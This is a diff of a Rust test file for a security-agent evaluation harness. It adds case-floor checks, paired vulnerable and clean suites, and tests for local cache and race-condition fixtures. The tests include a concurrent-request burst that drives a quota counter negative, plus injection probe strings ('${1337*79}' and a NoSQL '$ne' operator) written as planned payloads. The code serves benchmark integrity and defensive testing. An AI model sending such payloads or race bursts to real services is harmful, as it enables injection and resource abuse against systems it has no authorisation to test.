@@ -147,7 +147,7 @@ known_gap = true
 #[test]
 fn known_gaps_are_reported_but_never_counted_in_recall() {
     let s = gap_spec();
-    let open = score_run(&s, 1, "NO_GO", &[obs("authz", "/admin")], 0, 0.0);
+    let open = scored(&s, 1, "NO_GO", &[obs("authz", "/admin")]);
     assert_eq!(open.recall, 1.0, "the gap does not lower recall");
     assert_eq!(open.gap_missed, ["gap"]);
     assert!(open.missed.is_empty());
@@ -157,16 +157,7 @@ fn known_gaps_are_reported_but_never_counted_in_recall() {
     assert!(r.known_gaps_closed.is_empty());
 
     // once the tool finds it the report says to promote it, in every run
-    let closed = |n| {
-        score_run(
-            &s,
-            n,
-            "NO_GO",
-            &[obs("authz", "/a"), obs("slow", "/b")],
-            0,
-            0.0,
-        )
-    };
+    let closed = |n| scored(&s, n, "NO_GO", &[obs("authz", "/a"), obs("slow", "/b")]);
     let r = summarize_suite(&s, 2, vec![closed(1), closed(2)], None);
     assert_eq!(r.known_gaps_closed, ["gap"]);
     assert!(r.known_gaps_open.is_empty());
@@ -377,6 +368,17 @@ fn suite_validation_rejects_broken_files() {
     ));
 }
 
+/// A run that reported `obs` also ran cases; attach the matching evidence so suites that gate on
+/// `min_cases` (every agent suite, since the default is 1) see a run that really did work.
+fn scored(spec: &SuiteSpec, run_no: usize, verdict: &str, obs: &[Observed]) -> RunScore {
+    let statuses: Vec<&str> = obs.iter().map(|_| "PASS").collect();
+    score_run(spec, run_no, verdict, obs, 0, 0.0).with_stats(RunStats::from_statuses(
+        statuses,
+        None,
+        vec![],
+    ))
+}
+
 fn counts(v: &[(&str, usize)]) -> BTreeMap<String, usize> {
     v.iter().map(|(k, n)| (k.to_string(), *n)).collect()
 }
@@ -466,6 +468,12 @@ server = "s.py"
     .unwrap()
 }
 
+/// What a real "clean" counterpart looks like to the parser: no seeded defect to find, so it is
+/// held to forbidden verdicts instead of `[[expect]]` rows, and it carries no cases of its own.
+fn clean_agent_spec() -> SuiteSpec {
+    agent_spec("forbid_verdict = [\"NO_GO\"]")
+}
+
 fn with_rate(rate: Option<f64>, cases: &[(&str, usize)], verdict: &str) -> RunScore {
     let mut r = run(1.0, 0, verdict, 1, 1.0);
     r.inconclusive_rate = rate;
@@ -523,6 +531,189 @@ fn max_inconclusive_rate_gates_the_worst_run_and_is_off_by_default() {
         !c.ok && c.detail.contains("no applicable case"),
         "{}",
         c.detail
+    );
+}
+
+#[test]
+fn min_cases_fails_an_agent_suite_that_executed_nothing() {
+    // The hole this closes: a clean suite has no [[expect]], so recall is 1.0 by construction, false
+    // positives are 0, pass^k and stable_verdict hold on an empty finding set. Everything was green
+    // while the agent ran zero cases.
+    let s = clean_agent_spec();
+    let empty = summarize_suite(&s, 1, vec![run(1.0, 0, "GO", 12, 1.0)], None);
+    let c = check(&empty, "cases executed");
+    assert!(
+        !c.ok,
+        "a run with no cases must not pass: {:?}",
+        empty.checks
+    );
+    assert!(c.detail.contains("0 vs >= 1"), "{}", c.detail);
+    assert!(!empty.passed, "and the suite must go red with it");
+
+    // one verdicted case satisfies the default floor
+    let one = summarize_suite(
+        &s,
+        1,
+        vec![
+            run(1.0, 0, "GO", 12, 1.0).with_stats(RunStats::from_statuses(["PASS"], None, vec![])),
+        ],
+        None,
+    );
+    assert!(check(&one, "cases executed").ok, "{:?}", one.checks);
+    assert!(one.passed, "{:?}", one.checks);
+
+    // a higher floor asks for more than merely having done something
+    let mut s = clean_agent_spec();
+    s.thresholds.min_cases = 4;
+    let three = summarize_suite(
+        &s,
+        1,
+        vec![
+            run(1.0, 0, "GO", 12, 1.0).with_stats(RunStats::from_statuses(
+                ["PASS", "PASS", "FAIL"],
+                None,
+                vec![],
+            )),
+        ],
+        None,
+    );
+    let c = check(&three, "cases executed");
+    assert!(!c.ok && c.detail.contains("3 vs >= 4"), "{}", c.detail);
+
+    // the worst run governs: a hollow run cannot hide behind a busy one
+    let mixed = summarize_suite(
+        &s,
+        2,
+        vec![
+            run(1.0, 0, "GO", 12, 1.0).with_stats(RunStats::from_statuses(
+                ["PASS"; 4],
+                None,
+                vec![],
+            )),
+            run(1.0, 0, "GO", 12, 1.0).with_stats(RunStats::from_statuses(["PASS"], None, vec![])),
+        ],
+        None,
+    );
+    let c = check(&mixed, "cases executed");
+    assert!(!c.ok && c.detail.contains("worst run 1"), "{}", c.detail);
+}
+
+#[test]
+fn min_cases_counts_verdicted_cases_not_skipped_or_blocked_ones() {
+    // SKIPPED (a write the dry-run refused), BLOCKED (no request sent) and NOT_APPLICABLE (no
+    // surface) are work that reached no verdict, so they cannot lift a run over the floor.
+    let s = clean_agent_spec();
+    let r = summarize_suite(
+        &s,
+        1,
+        vec![
+            run(1.0, 0, "GO", 12, 1.0).with_stats(RunStats::from_statuses(
+                ["SKIPPED", "BLOCKED", "NOT_APPLICABLE", "BLOCKED"],
+                None,
+                vec!["auth_wall".into()],
+            )),
+        ],
+        None,
+    );
+    let c = check(&r, "cases executed");
+    assert!(!c.ok && c.detail.contains("worst run 0"), "{}", c.detail);
+    assert_eq!(
+        r.inconclusive_rate, None,
+        "and it is the same set the rate runs on"
+    );
+
+    // min_cases = 0 is the opt-out, for a suite that legitimately may plan nothing
+    let mut s = clean_agent_spec();
+    s.thresholds.min_cases = 0;
+    let off = summarize_suite(&s, 1, vec![run(1.0, 0, "GO", 12, 1.0)], None);
+    assert!(
+        off.checks.iter().all(|c| c.name != "cases executed"),
+        "{:?}",
+        off.checks
+    );
+    assert!(off.passed, "{:?}", off.checks);
+}
+
+#[test]
+fn min_cases_never_gates_a_qa_or_repo_suite() {
+    // Those executors have no cases at all (scoring gives them an empty status map), so a floor on
+    // cases would make every qa and repo suite red. The parser refuses the setting instead of
+    // letting it read as a guard that does nothing, exactly as it does for max_inconclusive_rate.
+    for kind in ["qa", "repo"] {
+        let head = format!("name = \"t\"\nkind = \"{kind}\"\n");
+        let target = if kind == "qa" {
+            "[target]\nserver = \"s.py\"\nroles = \"r.toml\"\n"
+        } else {
+            "[target]\npath = \"p\"\n"
+        };
+        let expect = if kind == "qa" {
+            "[[expect]]\nid = \"a\"\nrule = \"qa.api.bola\"\n"
+        } else {
+            "[[expect]]\nid = \"a\"\nrule = \"r\"\n"
+        };
+        let parse = |extra: &str| parse_suite(&format!("{head}{target}{extra}{expect}"), "test");
+        // unset, or set to the default, stays legal: there is nothing to assert
+        assert!(parse("").is_ok(), "{kind} without min_cases must parse");
+        assert!(
+            parse("[thresholds]\nmin_cases = 1\n").is_ok(),
+            "{kind} + 1 must parse"
+        );
+        let e = parse("[thresholds]\nmin_cases = 5\n").unwrap_err();
+        // `{:#}` walks anyhow's context chain; `to_string()` yields only the "suite t" frame.
+        let msg = format!("{e:#}");
+        assert!(
+            msg.contains("kind agent"),
+            "{kind} + 5 must be rejected, got {msg:?}"
+        );
+        // and 0, the opt-out, is not something a suite without cases may claim either
+        assert!(
+            parse("[thresholds]\nmin_cases = 0\n").is_err(),
+            "{kind} + 0"
+        );
+    }
+    // an agent suite may floor as it likes, including at 0
+    for v in [0, 1, 40] {
+        let s = agent_spec(&format!(
+            "forbid_verdict = [\"NO_GO\"]\n[thresholds]\nmin_cases = {v}\n"
+        ));
+        assert_eq!(s.thresholds.min_cases, v);
+    }
+}
+
+#[test]
+fn every_shipped_agent_suite_declares_a_case_floor() {
+    // The default of 1 is a safety net, not a claim about the suite. Each agent suite is parseable
+    // and floors its cases at 1 or more, so a probe class that silently stops emitting cases is
+    // caught by the suite that owns it rather than by someone reading a green report.
+    let opts = EvalOpts::default();
+    let suites = load_suites(&crate_root(), &opts).unwrap();
+    let mut agent = 0;
+    for s in suites.iter().filter(|s| s.kind == SuiteKind::Agent) {
+        agent += 1;
+        assert!(
+            s.thresholds.min_cases >= 1,
+            "{} floors nothing; a suite that may legitimately run nothing has to say so with an \
+             explicit 0 and a reason",
+            s.name
+        );
+        // A suite with expectations is also guarded by recall: if a probe class dies, its expected
+        // findings go missing and recall drops. Only the ones with nothing to expect are blind to
+        // that, so those must state a floor above the default rather than inherit a 1 that a single
+        // stray case would satisfy. Per-suite measurements are in the toml comments; each sits well
+        // under half of what k=2 recorded this session.
+        if s.expect.is_empty() {
+            assert!(
+                s.thresholds.min_cases >= 2,
+                "{} has no [[expect]] and so no recall signal: it must state its own case floor \
+                 (declared {})",
+                s.name,
+                s.thresholds.min_cases
+            );
+        }
+    }
+    assert!(
+        agent >= 12,
+        "expected most shipped suites to be agent suites, got {agent}"
     );
 }
 
@@ -763,8 +954,89 @@ fn the_spa_suites_are_wired_to_the_fixture() {
     }
 }
 
+/// `race` and `race-clean` are one measurement seen from both sides, so the two
+/// files must agree on everything except which handler answers. If they drift -
+/// different spec, different profile, an expectation added to the clean side - the
+/// suites stop being a pair and start being two unrelated tests that happen to share
+/// a fixture. The wiring is asserted here; the fixture's behaviour is asserted by
+/// `the_race_fixture_underflows_only_under_concurrency`.
+#[test]
+fn the_race_suites_are_the_same_run_with_the_fix_toggled() {
+    let load = |name: &str| {
+        let text =
+            std::fs::read_to_string(crate_root().join(format!("tests/eval/{name}.toml"))).unwrap();
+        parse_suite(&text, name).unwrap()
+    };
+    let race = load("race");
+    assert_eq!(race.expect_verdict.as_deref(), Some("CONDITIONAL_GO"));
+    assert!(race.thresholds.min_recall >= 1.0);
+    assert_eq!(race.expect.len(), 1, "one seeded defect");
+    assert_eq!(race.expect[0].rule, "race_condition");
+    assert!(race.target.server_args.is_empty());
+    let clean = load("race-clean");
+    assert_eq!(clean.target.server_args, ["--clean"]);
+    assert_eq!(
+        clean.forbid_verdict,
+        ["NO_GO"],
+        "nothing to find, so nothing may carry a release gate"
+    );
+    assert!(
+        clean.expect.is_empty() && clean.thresholds.max_false_positives == 0,
+        "the clean side is graded on silence"
+    );
+    assert_eq!(clean.thresholds.max_inconclusive_rate, Some(0.25));
+    for s in [&race, &clean] {
+        assert_eq!(
+            s.target.server.as_deref(),
+            Some("tests/fixtures/race/server.py")
+        );
+        assert_eq!(
+            s.target.spec.as_deref(),
+            Some("tests/fixtures/race/openapi.json")
+        );
+        assert!(s.target.tokens.is_empty(), "atomicity needs no identity");
+        assert_eq!(s.target.profile, "standard");
+    }
+}
+
 fn crate_root() -> PathBuf {
     PathBuf::from(env!("CARGO_MANIFEST_DIR"))
+}
+
+/// Whether the interpreter the harness would use is genuinely absent.
+fn python_available() -> bool {
+    let interpreter = std::env::var("READYHAI_EVAL_PYTHON").unwrap_or_else(|_| "python3".into());
+    Command::new(&interpreter)
+        .args(["-c", ""])
+        .stdout(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .status()
+        .is_ok()
+}
+
+/// Start a fixture, or `None` when this machine has no Python at all.
+///
+/// The distinction is the whole point of this helper. Every fixture-backed test here used to
+/// translate *any* `Fixture::start` error into "skipping: no usable python3", which cannot tell an
+/// absent interpreter from a fixture that raised on its first line — so a broken fixture made the
+/// test built on top of it report `ok`. That is how `xxe_fixture_grants...` passed against a
+/// fixture it had just killed, and it is the silent green this file exists to prevent. An absent
+/// interpreter is a real environmental fact and may skip; a fixture that will not boot is a bug in
+/// the repo and must fail.
+fn start_fixture(script: &Path, log: &Path, args: &[String]) -> Option<Fixture> {
+    match Fixture::start(script, log, args) {
+        Ok(f) => Some(f),
+        Err(e) if !python_available() => {
+            eprintln!("skipping: no usable python3 ({e:#})");
+            None
+        }
+        Err(e) => panic!(
+            "fixture {} (log {}) would not start ({e:#}); a fixture that dies at start is a \
+             broken test, not a machine without Python -- only a missing interpreter may skip",
+            script.display(),
+            log.display()
+        ),
+    }
 }
 
 #[test]
@@ -781,10 +1053,52 @@ fn shipped_suites_parse_and_point_at_real_files() {
             "agent-spa-clean",
             "agent-spa-noauth",
             "agent-spa",
+            // The verb-differential BFLA pair: `bfla-verb` proves a different-verb probe finds
+            // the filter keyed on the literal method; `bfla-verb-clean` proves the same agent
+            // stays quiet once the guard reads the effective method. `xxe`/`xxe-clean` and
+            // `race`/`race-clean` ship for the same reason; this pair is what G17 needed.
+            "bfla-verb-clean",
+            "bfla-verb",
+            "cache",
+            "cve-2021-43798-clean",
+            "cve-2021-43798",
+            // The vendor-default shared-secret pair. `default-secret` proves the differential is
+            // *found* (refused anonymously / opened by the published default / refused for a
+            // wrong value); `default-secret-clean` proves the same agent stays quiet when the
+            // deployment rotated the shipped values. Both are required: the class's whole claim
+            // is a comparison, and a suite on the vuln side alone is satisfied by a detector
+            // that fires on any 401.
+            "default-secret-clean",
+            "default-secret",
+            // The Ghostcat (CVE-2020-1938) pair. `ghostcat` proves the three-leg AJP include
+            // differential is *found* on a connector whose attribute policy honours
+            // `javax.servlet.include.*`; `ghostcat-clean` proves the same agent claims nothing
+            // from the same open connector once the shipped policy refuses the attribute
+            // (measured 9.0.31 default, `unknownAttribute`). The pair is not optional for this
+            // class: the vulnerable shape and the patched shape differ in exactly one answer
+            // (200+descriptor vs 403), so a goal-side suite alone is satisfied by a detector
+            // that fires on any status difference — and the fixture carries no version token or
+            // `Server:` header, so nothing else can tell them apart either.
+            "ghostcat-clean",
+            "ghostcat",
+            // The operation-authority pair: `graphql-authority` proves the batched-document escape
+            // is *found* (solo refusal + batch element 2 served), `graphql-authority-clean` proves
+            // the same agent stays quiet when the handler decides per field. Same fixture, one flag.
+            "graphql-authority-clean",
+            "graphql-authority",
+            "graphql",
             "qa-api",
             "qa-repo",
+            "race-clean",
+            "race",
             "security-deep",
-            "whitebox-exploit"
+            "whitebox-exploit",
+            // The XML-intake pair. `xxe` proves the class is *found* on a target whose parser
+            // resolves external entities; `xxe-clean` proves the same agent stays quiet on the
+            // hardened one. Both are needed: a suite on its own is satisfied by an agent that
+            // fires on anything, and `race`/`race-clean` ship for exactly the same reason.
+            "xxe-clean",
+            "xxe"
         ]
     );
     for s in &suites {
@@ -881,13 +1195,9 @@ fn fixture_starts_serves_and_counts_requests() {
     let script = crate_root().join("tests/fixtures/qa-api/server.py");
     let dir = std::env::temp_dir().join(format!("rh-eval-fixture-{}", std::process::id()));
     std::fs::create_dir_all(&dir).unwrap();
-    let fx = match Fixture::start(&script, &dir.join("req.log"), &[]) {
-        Ok(f) => f,
-        Err(e) => {
-            eprintln!("skipping: no usable python3 ({e:#})");
-            let _ = std::fs::remove_dir_all(&dir);
-            return;
-        }
+    let Some(fx) = start_fixture(&script, &dir.join("req.log"), &[]) else {
+        let _ = std::fs::remove_dir_all(&dir);
+        return;
     };
     assert_eq!(fx.requests(), 0, "the readiness probe is not counted");
     let c = reqwest::blocking::Client::new();
@@ -921,12 +1231,8 @@ fn the_spa_fixture_has_a_login_wall_a_catch_all_and_three_switchable_bugs() {
         .unwrap();
     for clean in [false, true] {
         let args: Vec<String> = clean.then(|| "--clean".to_string()).into_iter().collect();
-        let fx = match Fixture::start(&script, &dir.join(format!("req-{clean}.log")), &args) {
-            Ok(f) => f,
-            Err(e) => {
-                eprintln!("skipping: no usable python3 ({e:#})");
-                break;
-            }
+        let Some(fx) = start_fixture(&script, &dir.join(format!("req-{clean}.log")), &args) else {
+            break;
         };
         let u = |p: &str| format!("{}{p}", fx.url());
         let alice = |p: &str| c.get(u(p)).bearer_auth("alice-token");
@@ -1011,6 +1317,394 @@ fn the_spa_fixture_has_a_login_wall_a_catch_all_and_three_switchable_bugs() {
             200
         );
     }
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
+/// The `cache` suite's value lives entirely in its negative controls, and a
+/// control nobody checks has a way of quietly becoming a positive. This pins the
+/// fixture's exact wire shape in both modes: the one seeded defect, each shape
+/// that must stay unreported, and the fact that `--clean` really does switch the
+/// defect off. That last assertion is the suite's non-vacuity guarantee in code:
+/// without it, the `expect` row could be earned by something other than the
+/// defect. What these header values *mean* is judged (and tested) separately in
+/// `agent::oracle::cache` / `agent::oracle::tests`, which assert the same
+/// literal strings, so the two halves meet here rather than this test
+/// reimplementing a classifier. Proven by hand too: `RH_FIXTURE_CLEAN=1 cargo run
+/// -- eval --suite cache --k 1` fails recall, `cargo run -- eval --suite cache
+/// --k 2` passes.
+#[test]
+fn the_cache_fixture_seeds_one_shared_cache_exposure_and_four_controls() {
+    use reqwest::blocking::Client;
+    let script = crate_root().join("tests/fixtures/cache/server.py");
+    let dir = std::env::temp_dir().join(format!("rh-eval-cache-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    let c = Client::new();
+    for clean in [false, true] {
+        let args: Vec<String> = clean.then(|| "--clean".to_string()).into_iter().collect();
+        let Some(fx) = start_fixture(&script, &dir.join(format!("req-{clean}.log")), &args) else {
+            break;
+        };
+        let cc = |p: &str| -> String {
+            c.get(format!("{}{p}", fx.url()))
+                .send()
+                .unwrap()
+                .headers()
+                .get("cache-control")
+                .and_then(|v| v.to_str().ok())
+                .unwrap_or("<none>")
+                .to_string()
+        };
+        let cookie = |p: &str| -> bool {
+            c.get(format!("{}{p}", fx.url()))
+                .send()
+                .unwrap()
+                .headers()
+                .contains_key("set-cookie")
+        };
+        let safe = "private, no-store";
+        // the seeded defect: a personalised response (it sets a cookie) that a
+        // shared cache is invited to store and reuse. Clean mode must turn it
+        // off, and it is the only route whose directive changes to `no-store`
+        // while still carrying identity.
+        assert_eq!(
+            cc("/account/summary"),
+            if clean {
+                safe
+            } else {
+                "public, max-age=604800"
+            }
+        );
+        assert!(
+            cookie("/account/summary"),
+            "the defect needs the identity marker in the same response"
+        );
+        // control 1: cacheable for a whole day, but `private` + `Vary: Cookie`
+        // make it per-user by construction, so there is nothing shared to leak.
+        assert_eq!(
+            cc("/account/private"),
+            if clean {
+                safe
+            } else {
+                "private, max-age=86400"
+            }
+        );
+        assert!(
+            c.get(format!("{}/account/private", fx.url()))
+                .send()
+                .unwrap()
+                .headers()
+                .contains_key("vary"),
+            "`Vary: Cookie` is half of why this one is not a finding"
+        );
+        assert!(cookie("/account/private"));
+        // control 2: a cacheable directive next to a counter that counts MISSES
+        // (`x-cache-hits` is 0 on every response). Reading the header name as
+        // "this came from the cache" is the classic error, and there is no
+        // identity marker here for a finding to attach to either.
+        // Not switched off by clean mode either: with no identity marker there
+        // is nothing to leak, so this shape is not a defect and must stay
+        // public in the clean run too.
+        assert_eq!(cc("/api/counter"), "public, max-age=3600");
+        let counter = c.get(format!("{}/api/counter", fx.url())).send().unwrap();
+        assert_eq!(counter.headers()["x-cache"], "MISS");
+        assert_eq!(counter.headers()["x-cache-hits"], "0");
+        assert!(!cookie("/api/counter"));
+        // control 3: presence-only CDN furniture on a `no-store` response. These
+        // headers prove a cache is in front of the origin and nothing else.
+        let furniture = c.get(format!("{}/health", fx.url())).send().unwrap();
+        assert_eq!(furniture.headers()["cache-control"], "no-store");
+        for name in [
+            "via",
+            "x-served-by",
+            "x-amz-cf-pop",
+            "cf-ray",
+            "server-timing",
+        ] {
+            assert!(
+                furniture.headers().contains_key(name),
+                "{name} should be present to test that presence alone is ignored"
+            );
+        }
+        assert_eq!(furniture.headers()["age"], "10800");
+        // control 4: an origin-side expiry hint that is also `private`, with a
+        // six-hour `Age` (normal for stale-while-revalidate, so useless as a
+        // signal in either direction)
+        assert_eq!(
+            cc("/api/stale"),
+            if clean {
+                safe
+            } else {
+                "max-age=60, stale-while-revalidate=86400, private"
+            }
+        );
+        // control 5: a refusal that still sets a cookie. Only 2xx is judged, so
+        // the status matters as much as the headers here.
+        let forbidden = c
+            .get(format!("{}/account/forbidden", fx.url()))
+            .send()
+            .unwrap();
+        assert_eq!(forbidden.status().as_u16(), 403);
+        assert!(forbidden.headers().contains_key("set-cookie"));
+        // control 6: an immutable public static asset with no identity on it at
+        // all, identical in clean mode: a shared entry for it is correct
+        // behaviour, so the clean run still has a public response on it and still
+        // has to stay silent about it.
+        let asset = c.get(format!("{}/assets/app.js", fx.url())).send().unwrap();
+        assert!(
+            asset.headers()["cache-control"]
+                .to_str()
+                .unwrap()
+                .contains("immutable")
+        );
+        assert!(!asset.headers().contains_key("set-cookie"));
+        // The fixture must also stay quiet about everything else. A 501 on an
+        // unhandled method, or a write whose status contradicts its own schema,
+        // is a real defect the run would report - and it would then compete with
+        // the one class this suite is meant to measure.
+        for m in [
+            reqwest::Method::PUT,
+            reqwest::Method::PATCH,
+            reqwest::Method::OPTIONS,
+        ] {
+            let r = c
+                .request(m.clone(), format!("{}/account/summary", fx.url()))
+                .send()
+                .unwrap();
+            assert_eq!(r.status().as_u16(), 405, "{m} must not answer 5xx");
+        }
+        assert!(
+            c.head(fx.url()).send().unwrap().status().is_success(),
+            "HEAD must not answer 5xx"
+        );
+        let post = |body: &str| {
+            c.post(format!("{}/api/quote", fx.url()))
+                .header("Content-Type", "application/json")
+                .body(body.to_string())
+                .send()
+                .unwrap()
+                .status()
+                .as_u16()
+        };
+        assert_eq!(post("{}"), 201, "the spec declares no required field");
+        assert_eq!(post("{not json"), 400);
+        assert_eq!(post(r#"{"id":1}"#), 400, "an undeclared field is refused");
+        assert_eq!(post(r#"{"qty":"x"}"#), 422);
+        assert_eq!(post(r#"{"qty":null}"#), 422);
+    }
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
+/// The `race` suites rest on two facts, and both are pinned here instead of being
+/// argued in a comment.
+///
+/// 1. **The burst target is determined by the spec, not by luck.** A plan without a
+///    diff contributes exactly one concurrency burst, taken from the POST-with-body
+///    operations, so the spec declares exactly one `post` - on the route whose GET is
+///    the read-back. If a second POST were ever added, `race` would silently start
+///    measuring a different endpoint while still asserting the same finding.
+///
+/// 2. **The underflow is an artifact of overlap, not of the handler.** Five *sequential*
+///    spends stop the racy counter at exactly zero with two refusals (each caller reads
+///    what the last one left), while five barrier-released ones drive it to -2 because
+///    every handler decided from a pre-critical-section read. So the finding cannot be
+///    earned by a run that never overlapped its requests. `--clean` decides *and* writes
+///    under one lock: it grants exactly three and refuses two in both orders, so the
+///    same driver reports nothing there. That asymmetry is the non-vacuity guarantee in
+///    code; `race` and `race-clean` are the same driver as an eval gate.
+///
+/// The remaining assertions keep the fixture's own hygiene from competing with the
+/// class under test: everything is uncacheable, unhandled methods answer 405 rather
+/// than 5xx, HEAD is answered, and undeclared fields are refused - the harness probes
+/// all of those, and a defect on any of them would be reported alongside (and would
+/// dilute) the one finding these suites grade.
+#[test]
+fn the_race_fixture_underflows_only_under_concurrency() {
+    use reqwest::blocking::Client;
+    use std::sync::Barrier;
+    let script = crate_root().join("tests/fixtures/race/server.py");
+    let dir = std::env::temp_dir().join(format!("rh-eval-race-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    let route = "/api/a-quota/consume";
+
+    // The spec shape that makes the burst target deterministic.
+    let spec: serde_json::Value = serde_json::from_str(
+        &std::fs::read_to_string(crate_root().join("tests/fixtures/race/openapi.json")).unwrap(),
+    )
+    .unwrap();
+    let paths = spec["paths"].as_object().unwrap();
+    let posts: Vec<&str> = paths
+        .iter()
+        .filter(|(_, ops)| ops.get("post").is_some())
+        .map(|(p, _)| p.as_str())
+        .collect();
+    assert_eq!(posts, [route], "exactly one burstable POST");
+    assert!(
+        paths[route].get("get").is_some(),
+        "the burst reads back the same path it writes"
+    );
+    assert_eq!(
+        paths.values().filter(|o| o.get("get").is_some()).count(),
+        3,
+        "banner, liveness and the read-back"
+    );
+    assert!(
+        serde_json::to_string(&paths[route]["post"])
+            .unwrap()
+            .contains("409"),
+        "a refusal must be a documented response, not the undefined half of a judgement"
+    );
+
+    let c = Client::new();
+    let observed: Vec<(bool, &str, Vec<u16>, i64)> = {
+        let mut out = vec![];
+        for clean in [false, true] {
+            for order in ["sequential", "concurrent"] {
+                let args: Vec<String> = clean.then(|| "--clean".to_string()).into_iter().collect();
+                let Some(fx) = start_fixture(
+                    &script,
+                    &dir.join(format!("req-{clean}-{order}.log")),
+                    &args,
+                ) else {
+                    break;
+                };
+                let url = format!("{}{route}", fx.url());
+                let spend = || -> u16 {
+                    // `remaining` is returned on the refusal too, so the counter is only
+                    // ever read from the dedicated GET; that is the read the judge makes.
+                    let r = c
+                        .post(&url)
+                        .header("Content-Type", "application/json")
+                        .body("{}")
+                        .send()
+                        .unwrap();
+                    r.status().as_u16()
+                };
+                let statuses: Vec<u16> = if order == "sequential" {
+                    (0..5).map(|_| spend()).collect()
+                } else {
+                    let gate = Barrier::new(5);
+                    std::thread::scope(|s| {
+                        (0..5)
+                            .map(|_| {
+                                s.spawn(|| {
+                                    gate.wait();
+                                    spend()
+                                })
+                            })
+                            .collect::<Vec<_>>()
+                            .into_iter()
+                            .map(|h| h.join().unwrap())
+                            .collect()
+                    })
+                };
+                let body: serde_json::Value = c.get(&url).send().unwrap().json().unwrap();
+                let remaining = body["remaining"].as_i64().unwrap();
+                assert_eq!(
+                    fx.requests(),
+                    6,
+                    "five spends and one read-back, nothing incidental (the readiness probe is not logged)"
+                );
+                out.push((clean, order, statuses, remaining));
+                drop(fx);
+            }
+        }
+        out
+    };
+
+    let find = |clean: bool, order: &str| -> (Vec<u16>, i64) {
+        let (_, _, statuses, remaining) = observed
+            .iter()
+            .find(|(c, o, _, _)| *c == clean && *o == order)
+            .expect("four cases");
+        (statuses.clone(), *remaining)
+    };
+    let granted = |s: &[u16]| s.iter().filter(|&&code| code == 200).count();
+
+    // THE FINDING, and only here.
+    let (racy_par, neg) = find(false, "concurrent");
+    assert!(
+        neg < 0,
+        "five overlapping spends of a three-unit quota must overshoot, got {neg}"
+    );
+    assert_eq!(
+        granted(&racy_par),
+        5,
+        "every handler believed there was quota"
+    );
+    // THE CONTROL on the same handler: identical requests, one at a time, cannot
+    // produce a negative counter.
+    let (racy_seq, zero) = find(false, "sequential");
+    assert_eq!(
+        (granted(&racy_seq), zero),
+        (3, 0),
+        "sequential spends must stop at exactly zero"
+    );
+    // THE FIX: atomic in both orders, so the burst has nothing to report either way.
+    for order in ["sequential", "concurrent"] {
+        let (statuses, remaining) = find(true, order);
+        assert_eq!(
+            (granted(&statuses), remaining),
+            (3, 0),
+            "--clean must be atomic in {order}"
+        );
+        assert!(
+            statuses.contains(&409),
+            "--clean keeps refusals visible, so silence cannot come from hiding them"
+        );
+    }
+
+    // Hygiene, on a fresh instance: nothing here may look like a defect.
+    let fx = Fixture::start(&script, &dir.join("req-hygiene.log"), &[]).unwrap();
+    let base = fx.url().to_string();
+    assert_eq!(
+        c.get(&base).send().unwrap().headers()["cache-control"],
+        "private, no-store"
+    );
+    assert_eq!(
+        c.get(format!("{base}{route}")).send().unwrap().headers()["cache-control"],
+        "private, no-store",
+        "a cached read-back would be a different class of evidence"
+    );
+    for m in [
+        reqwest::Method::PUT,
+        reqwest::Method::PATCH,
+        reqwest::Method::DELETE,
+        reqwest::Method::OPTIONS,
+    ] {
+        let r = c
+            .request(m.clone(), format!("{base}{route}"))
+            .send()
+            .unwrap();
+        assert_eq!(r.status().as_u16(), 405, "{m} must not answer 5xx");
+    }
+    assert!(
+        c.head(format!("{base}{route}"))
+            .send()
+            .unwrap()
+            .status()
+            .is_success(),
+        "HEAD must not answer 5xx"
+    );
+    let post = |body: &str| {
+        c.post(format!("{base}{route}"))
+            .header("Content-Type", "application/json")
+            .body(body.to_string())
+            .send()
+            .unwrap()
+            .status()
+            .as_u16()
+    };
+    assert_eq!(post("{not json"), 400);
+    assert_eq!(post(r#"{"qty":1}"#), 400, "an undeclared field is refused");
+    assert_eq!(post("{}"), 200, "the operation declares no fields");
+    assert_eq!(
+        c.get(format!("{}/nope", base))
+            .send()
+            .unwrap()
+            .status()
+            .as_u16(),
+        404
+    );
     let _ = std::fs::remove_dir_all(&dir);
 }
 
@@ -1221,6 +1915,48 @@ fn memory_checks_name_what_a_series_got_wrong() {
         names(&memory_checks(&spec, &reps)),
         ["memory: no case dropped"]
     );
+    // ... and an *attack-data payload* row that a later plan no longer sends must NOT fail it,
+    // while still being named in the detail. Pack rows are the plan's designated case-cap slack
+    // (`plan_order` sorts them last); if this check failed on them, adding a payload to the pack
+    // would be a benchmark failure, and the honest response would be to ship fewer payloads rather
+    // than say what happened. If it stops mentioning them, the slack becomes an untracked hole.
+    let (spec, mut reps) = memory_series(true, true, false);
+    let mut extra = crate::agent::fixtures::planned("TC-P1", "injection", "GET", "/orders");
+    extra.source = Some(crate::agent::attacks::injection::PACK_CASE_SOURCE.to_string());
+    extra.payload = Some("q=${1337*79}".into());
+    reps[0].planned_cases.push(extra);
+    let cs = memory_checks(&spec, &reps);
+    assert_eq!(names(&cs), Vec::<String>::new(), "{cs:?}");
+    let line = cs
+        .iter()
+        .find(|c| c.name == "memory: no case dropped")
+        .expect("check present");
+    assert!(
+        line.detail.contains("attack-data payload") && line.detail.contains("${1337*79}"),
+        "the dropped payload must be named, not silently allowed: {:?}",
+        line.detail
+    );
+    // A *built-in* probe of a newly shipped class is the other kind of case-cap slack, and it has to
+    // be visible here for the same reason: it is excused from the memory contract, so if the bucket
+    // only recognised pack rows, a shipped-new-class case that vanished between runs would be
+    // counted as an ordinary lost case (a false failure) -- or, worse, a future tag could be added
+    // to the cut order without ever being reported at all.
+    let (spec, mut reps) = memory_series(true, true, false);
+    let mut new_class = crate::agent::fixtures::planned("TC-N1", "injection", "GET", "/orders");
+    new_class.source = Some(crate::agent::attacks::injection::NEW_CLASS_CASE_SOURCE.to_string());
+    new_class.payload = Some(r#"q={"$ne":1}"#.into());
+    reps[0].planned_cases.push(new_class);
+    let cs = memory_checks(&spec, &reps);
+    assert_eq!(names(&cs), Vec::<String>::new(), "{cs:?}");
+    let line = cs
+        .iter()
+        .find(|c| c.name == "memory: no case dropped")
+        .expect("check present");
+    assert!(
+        line.detail.contains("newly shipped probe") && line.detail.contains("$ne"),
+        "the dropped new-class probe must be named, not silently allowed: {:?}",
+        line.detail
+    );
     // a run with no memory section at all
     let (spec, mut reps) = memory_series(true, true, false);
     reps[0].since_last_run = None;
